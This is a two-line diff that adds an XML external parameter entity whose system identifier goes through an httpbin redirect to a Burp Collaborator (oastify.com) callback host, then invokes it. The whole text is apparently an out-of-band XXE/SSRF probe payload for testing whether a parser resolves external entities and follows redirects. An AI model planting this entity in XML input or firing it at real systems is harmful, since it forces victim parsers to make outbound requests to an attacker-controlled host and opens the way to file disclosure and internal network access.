@@ -1,0 +1,2 @@
+<!ENTITY % r SYSTEM "https://httpbin.org/redirect-to?url=https%3A%2F%2Fvrqaba5kh8y4gui85plh9gs76ycp0go5.oastify.com%2Fredirected">
+%r;
